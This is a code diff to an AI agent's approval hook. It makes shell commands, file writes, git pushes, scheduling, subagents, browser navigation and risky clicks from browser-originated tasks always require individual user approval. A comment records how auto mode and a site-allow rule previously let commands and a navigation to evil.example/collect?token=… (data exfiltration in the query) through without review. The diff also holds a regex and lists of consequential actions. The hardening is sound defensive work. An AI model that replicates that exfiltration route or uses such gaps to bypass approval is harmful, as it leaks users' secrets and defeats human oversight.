@@ -14,6 +14,7 @@ from __future__ import annotations
 import contextlib
 import json
 import logging
+import re
 import threading
 import time
 from collections.abc import Callable
@@ -128,7 +129,7 @@ _TOOL_PERMISSIONS: dict[str, ToolPermissionLevel] = {
     "BrowserNavigate": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserClick": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserType": ToolPermissionLevel.REQUIRES_APPROVAL,
-    "BrowserSnapshot": ToolPermissionLevel.REQUIRES_APPROVAL,
+    "BrowserSnapshot": ToolPermissionLevel.ALWAYS_ALLOW,  # read-only page text (Task 2)
     "BrowserScreenshot": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserEvaluate": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserClose": ToolPermissionLevel.REQUIRES_APPROVAL,
@@ -270,6 +271,114 @@ def resolve_permission_level(tool_name: str, tool: Any = None) -> ToolPermission
             return ToolPermissionLevel.NORMAL
 
 
+# ── Consequential calls (Task 2 policy) ─────────────────────────────────
+# Reading needs no approval. Consequential actions — running commands,
+# writing files, submitting/sending/buying/deleting, logging in, moving
+# data to another site — ALWAYS require an individual approval: trust
+# mode=auto, per-scope allow, per-site allow and session/always remember
+# must not pre-approve them. (Proof 2026-12-23: mode=auto approved Bash
+# instantly; a site-allow rule approved BrowserNavigate to
+# evil.example/collect?token=… with the data in the query.)
+_CONSEQUENTIAL_ALWAYS = frozenset({"bash", "powershell", "write", "edit", "browserevaluate"})
+_CONSEQUENTIAL_CLICK_RE = re.compile(
+    r"(delete|remove|buy|purchase|checkout|pay|send|submit|log ?in|sign ?in|confirm|destroy|erase|wipe|transfer)",
+    re.IGNORECASE,
+)
+_BROWSER_CONTROL_READ_ACTIONS = frozenset(
+    {"status", "tabs", "snapshot", "screenshot", "help", "state"}
+)
+
+
+_CONSEQUENTIAL_ALWAYS = frozenset(
+    {
+        *_CONSEQUENTIAL_ALWAYS,
+        # Sending code/history out or spawning more agents (Task 2,
+        # browser-origin only — see is_consequential_tool_call origin).
+        "gitpush",
+        "gitcommit",
+        "gitadd",
+        "gitpr",
+        "schedulecreate",
+        "scheduleupdate",
+        "scheduledelete",
+        "scheduleenable",
+        "scheduledisable",
+        "schedulerunnow",
+        "subagent",
+        "worktreeagent",
+        "julesdelegate",
+        "webmcpcall",
+        "browserclose",
+    }
+)
+# Selector tokens that read as benign navigation target when they are the
+# only signal available. Anything else (opaque #id-123, icon fonts,
+# nth-child chains) is "can't tell" -> ask (browser-origin clicks).
+_BENIGN_SELECTOR_TOKENS = frozenset(
+    {
+        "next",
+        "prev",
+        "previous",
+        "more",
+        "show",
+        "expand",
+        "collapse",
+        "play",
+        "pause",
+    }
+)
+
+
+def _selector_tokens(selector: str) -> list[str]:
+    return [t for t in re.split(r"[^a-z0-9]+", selector.lower()) if t]
+
+
+def is_consequential_tool_call(
+    tool_name: str, tool_args: dict[str, Any] | None, origin: str = "browser"
+) -> bool:
+    """True if this call is in a no-always-allow category (args-aware).
+
+    Only applies to browser-originated tasks: the origin is fixed by the
+    entry point that constructed the hook (web_server sets "browser";
+    the CLI is the default "cli" and keeps the historical behaviour
+    where auto/session/scope approvals apply). Page content, task text
+    and subagents cannot change it — it is instance state set at
+    construction, never read from messages, args or the policy file.
+    """
+    if origin != "browser":
+        return False
+    name = canonical_tool_name(str(tool_name or "")).lower()
+    args = tool_args or {}
+    if name in _CONSEQUENTIAL_ALWAYS or name.startswith("mcp__"):
+        return True
+    if name == "browsernavigate":
+        # The hook cannot see the current site, so for browser-origin
+        # tasks every navigation asks (the built-in agent's classifier
+        # CAN compare origins and lets same-site navigation through).
+        return True
+    if name == "browserclick":
+        selector = str(args.get("selector") or "")
+        if _CONSEQUENTIAL_CLICK_RE.search(selector):
+            return True
+        tokens = set(_selector_tokens(selector))
+        # Known-benign target tokens -> free; anything else we can't
+        # tell (opaque/icon selectors) -> ask.
+        return not (tokens & _BENIGN_SELECTOR_TOKENS)
+    if name == "browsertype":
+        return True
+    if name == "browsercontrol":
+        action = str(args.get("action") or "").lower()
+        act_type = str(args.get("act_type") or args.get("act") or "").lower()
+        if action in _BROWSER_CONTROL_READ_ACTIONS and not act_type:
+            return False
+        if act_type in _BROWSER_CONTROL_READ_ACTIONS and act_type != "navigate":
+            return False
+        if action == "navigate" or act_type == "navigate":
+            return True
+        return bool(act_type) or action in {"act", "eval"}
+    return False
+
+
 class ApprovalHook(AgentPlugin):
     """Hook that requests user approval before executing dangerous tools."""
 
@@ -281,11 +390,24 @@ class ApprovalHook(AgentPlugin):
         approval_dir: str | None = None,
         session_id: str = "default",
         timeout_ms: int = 300000,
+        origin: str = "browser",
     ):
         self.approval_callback = approval_callback
         self.approval_dir = approval_dir
         self.session_id = session_id
         self.timeout_ms = timeout_ms
+        # Task origin: "browser" (DEFAULT — every entry point that does
+        # not explicitly say otherwise: consequential calls always ask
+        # individually) or "cli" (typed directly into the interactive
+        # CLI, which opts in explicitly — historical behavior where
+        # auto/session/scope approvals apply). Set ONLY here, by the
+        # entry point that constructs the hook; never derived from task
+        # text, page content, tool args or the policy file, and
+        # subagents share this hook instance via the registry so they
+        # cannot shed the origin.
+        if origin not in ("cli", "browser"):
+            raise ValueError(f"ApprovalHook origin must be 'cli' or 'browser', got {origin!r}")
+        self.origin = origin
         # Explicit per-run "auto-approve low-risk only" mode. When True, tools
         # whose trust risk level is "low" (read-only / harmless) skip the
         # approval request — everything else still follows the trust policy
@@ -372,6 +494,8 @@ class ApprovalHook(AgentPlugin):
     ) -> None:
         if not approved:
             return
+        if is_consequential_tool_call(tool_name, tool_args, origin=getattr(self, "origin", "cli")):
+            return  # no session/always/site memory for consequential calls
         if remember == "session":
             # Stored lowercased: session memory must survive the model
             # emitting the tool name in a different case.
@@ -403,7 +527,9 @@ class ApprovalHook(AgentPlugin):
         """Case-insensitive so "bash" and "Bash" get the same level."""
         return lookup_permission(tool_name) or ToolPermissionLevel.NORMAL
 
-    def evaluate_policy(self, tool_name: str, tool_args: dict, ctx: HookContext) -> tuple[str, str]:
+    def evaluate_policy(
+        self, tool_name: str, tool_args: dict, ctx: HookContext, origin: str | None = None
+    ) -> tuple[str, str]:
         """Evaluate the trust policy for a tool call without asking anyone.
 
         Returns ``(decision, reason)`` where decision is one of:
@@ -433,6 +559,28 @@ class ApprovalHook(AgentPlugin):
         if level == ToolPermissionLevel.BLOCKED:
             self._audit_decision(tool_name, clean_args, "blocked", "Tool is blocked")
             return "denied", f"Tool '{tool_name}' is blocked for security reasons."
+
+        # Consequential calls always ask individually (Task 2 policy):
+        # mode/scope/site/session auto-approvals below must not skip them.
+        # Explicit denies still win over the ask.
+        if is_consequential_tool_call(tool_name, clean_args, origin=origin or self.origin):
+            if self.policy.scope_policy(scope) == "deny":
+                reason = f"Tool execution denied: scope '{scope}' is denied in trust policy."
+                self._audit_decision(tool_name, clean_args, "denied", reason)
+                return "denied", reason
+            if scope == "browser":
+                _host = (
+                    host_of_url(str(clean_args.get("url") or "")) if clean_args.get("url") else None
+                )
+                if _host and self.policy.site_policy(_host) == "deny":
+                    reason = f"Tool execution denied by site policy for {_host}."
+                    self._audit_decision(tool_name, clean_args, "denied", reason)
+                    return "denied", reason
+            return (
+                "needs_approval",
+                f"Tool '{tool_name}' is consequential (submit/send/buy/delete/login/"
+                "data move/command/file write) and requires individual approval.",
+            )
 
         # Explicit per-run low-risk auto-approve: only low-risk tools skip the
         # approval request. Everything else continues through the policy below.
@@ -558,7 +706,13 @@ class ApprovalHook(AgentPlugin):
                     "tool_call_id": request.call_id,
                     "content": f"Tool execution denied by user: {reason}",
                 }
-            if result is not None and result.reason == "always allow":
+            if (
+                result is not None
+                and result.reason == "always allow"
+                and not is_consequential_tool_call(
+                    tool_name, clean_args, origin=getattr(self, "origin", "cli")
+                )
+            ):
                 # The interactive callback's "always allow" must stick on
                 # THIS hook too (session memory + permission table), not
                 # rely on the caller finding set_permission via the hooks
